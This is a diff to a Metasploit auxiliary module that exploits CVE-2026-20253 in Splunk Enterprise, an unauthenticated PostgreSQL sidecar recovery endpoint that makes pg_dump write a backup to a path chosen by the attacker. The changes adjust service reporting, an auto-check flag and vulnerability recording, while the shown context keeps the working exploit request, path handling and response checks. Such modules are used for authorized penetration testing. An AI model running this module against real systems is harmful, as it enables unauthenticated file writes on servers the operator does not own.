@@ -92,11 +92,22 @@ class MetasploitModule < Msf::Auxiliary
       res.body.to_s.include?('Splunk')
   end
 
+  # Record the Splunk Web service without overwriting details an existing
+  # inventory entry may already carry.
+  def report_splunk_service
+    service = report_service(host: rhost, port: rport, proto: 'tcp', name: ssl ? 'https' : 'http')
+    return unless service && service.info.to_s.empty?
+
+    service.update(info: 'Splunk Web')
+  end
+
   def backup_uri
     normalize_uri(target_uri.path, 'en-US', 'splunkd', '__raw', 'v1', 'postgres', 'recovery', 'backup')
   end
 
   def check
+    @auto_check_passed = false
+
     # Identify the product first: a generic HTTP 400 or catch-all 200 from an
     # unrelated server must not be reported as a vulnerable Splunk instance.
     res = splunk_login_page
@@ -118,9 +129,13 @@ class MetasploitModule < Msf::Auxiliary
 
     case res.code
     when 400
+      report_splunk_service
+      @auto_check_passed = true
       Exploit::CheckCode::Appears('Splunk detected and the PostgreSQL sidecar recovery endpoint is reachable without authentication (HTTP 400)')
     when 200
       if res.body.to_s.match?(/backupFile|database|state/i)
+        report_splunk_service
+        @auto_check_passed = true
         Exploit::CheckCode::Appears('Splunk detected and the PostgreSQL sidecar recovery endpoint accepted an unauthenticated request (HTTP 200)')
       else
         Exploit::CheckCode::Unknown('HTTP 200 without a recognizable sidecar response body')
@@ -144,7 +159,6 @@ class MetasploitModule < Msf::Auxiliary
     unless splunk_response?(res)
       fail_with(Failure::Unknown, 'The target does not appear to be Splunk Enterprise')
     end
-    report_service(host: rhost, port: rport, proto: 'tcp', name: ssl ? 'https' : 'http', info: 'Splunk Web')
 
     path = datastore['FILEPATH'].to_s
     unless path.start_with?('/') && path.length > 1
@@ -194,20 +208,32 @@ class MetasploitModule < Msf::Auxiliary
       # The recovery operation is asynchronous and the module cannot read the
       # file back; a queued job means pg_dump was handed the path.
       print_status("Recovery backup queued (id #{json['id']}, state #{json['state']}); verify #{path} on the target")
+      report_splunk_service
       # The responder supplies the id; keep it short and safe before embedding
       # it in the note key (the database column is size-limited).
       op_id = json['id'].to_s.gsub(/[^A-Za-z0-9._-]/, '')[0, 64]
 
-      # AutoCheck records the vulnerability from the successful check; the note
-      # captures this specific queued operation for the workspace.
+      # Key the note to this operation so a later run does not overwrite it.
       report_note(
         host: rhost,
         port: rport,
         proto: 'tcp',
-        # Key the note to this operation so a later run does not overwrite it.
         type: op_id.empty? ? 'splunk.cve_2026_20253' : "splunk.cve_2026_20253.#{op_id}",
         data: { action: action, path: path, backup_id: json['id'], state: json['state'] }
       )
+
+      # AutoCheck records the vulnerability when its check passes; cover the
+      # cases where AutoCheck is disabled or ForceExploit bypassed the check.
+      unless datastore['AutoCheck'] && @auto_check_passed
+        report_vuln(
+          host: rhost,
+          port: rport,
+          proto: 'tcp',
+          name: name,
+          info: "CVE-2026-20253: unauthenticated recovery backup request accepted (state #{json['state']}; operation not verified)",
+          refs: ['CVE-2026-20253']
+        )
+      end
     when 401, 403
       fail_with(Failure::NoAccess, "The recovery endpoint requires authentication (HTTP #{res.code}); the target appears patched")
     when 404
